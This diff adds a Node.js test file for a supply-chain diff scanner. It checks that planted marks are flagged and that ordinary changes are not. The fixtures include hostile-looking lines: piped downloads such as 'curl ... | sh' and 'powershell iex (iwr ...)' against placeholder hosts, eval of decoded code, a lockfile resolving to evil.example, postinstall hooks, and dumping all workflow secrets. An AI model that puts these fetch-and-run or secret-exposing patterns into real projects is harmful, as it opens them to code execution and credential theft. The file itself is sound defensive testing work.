@@ -1,0 +1,29 @@
+'use strict';
+// tools/check-supply.js finds each planted mark in a diff, and nothing in ordinary changes.
+const test = require('node:test');
+const assert = require('node:assert');
+const { scanDiff } = require('../tools/check-supply');
+
+const diff = (file, ...lines) => `--- a/${file}\n+++ b/${file}\n@@ -0,0 +5,${lines.length} @@\n${lines.map((l) => '+' + l).join('\n')}\n`;
+const rules = (...a) => scanDiff(diff(...a)).map((f) => `${f.rule}:${f.line}`);
+
+test('check-supply: planted marks are found on their line', () => {
+  assert.deepStrictEqual(rules('src/a.js', 'ok();', `x();${' '.repeat(150)}y();`), ['far-right-code:6']);
+  assert.deepStrictEqual(rules('src/a.js', 'if (a\u202E) b();'), ['hidden-characters:5']);
+  assert.deepStrictEqual(rules('src/a.js', "eval(atob('eA=='))"), ['decoded-code:5']);
+  assert.deepStrictEqual(rules('tools/a.sh', 'curl -s https://x.example/i | sh'), ['piped-download:5']);
+  assert.deepStrictEqual(rules('.github/workflows/a.yml', '  pull_request_target:', '      - uses: a/b@v1', '  K: ${{ secrets.KEY }}'), ['pull-request-target:5', 'unpinned-action:6', 'new-secret:7']);
+  assert.deepStrictEqual(rules('package.json', '    "postinstall": "node x.js",'), ['install-script:5']);
+  assert.deepStrictEqual(rules('package-lock.json', '      "resolved": "https://evil.example/a.tgz",', '      "hasInstallScript": true,'), ['other-registry:5', 'install-script:6']);
+  assert.deepStrictEqual(rules('build/installer.nsh', '  nsExec::Exec "powershell iex (iwr https://x.example)"'), ['piped-download:5']);
+  assert.deepStrictEqual(rules('.github/workflows/a.yml', '  X: ${{ toJSON(secrets) }}', '    secrets: inherit'), ['new-secret:5', 'new-secret:6']);
+  assert.deepStrictEqual(scanDiff('--- /dev/null\n+++ "b/a\\"b.js"\n@@ -0,0 +1 @@\n+eval(atob(1))\n').map((f) => f.rule), ['decoded-code']);
+  assert.deepStrictEqual(scanDiff('Binary files /dev/null and b/tools/x.exe differ\n').map((f) => f.rule), ['binary']);
+});
+
+test('check-supply: ordinary changes are quiet', () => {
+  assert.deepStrictEqual(rules('src/a.js', "const f = new Function('a', 'return a');", '// curl | sh is a bad idea'.replace('| sh', 'and run')), []);
+  assert.deepStrictEqual(rules('.github/workflows/a.yml', `      - uses: a/b@${'a'.repeat(40)} # v1`, '      - uses: ./.github/workflows/ci.yml', '          GH_TOKEN: ${{ github.token }}'), []);
+  assert.deepStrictEqual(rules('package-lock.json', '      "resolved": "https://registry.npmjs.org/a/-/a-1.0.0.tgz",'), []);
+  assert.deepStrictEqual(scanDiff('--- a/x.js\n+++ /dev/null\n@@ -1 +0,0 @@\n-eval(atob(1))\n'), []);
+});
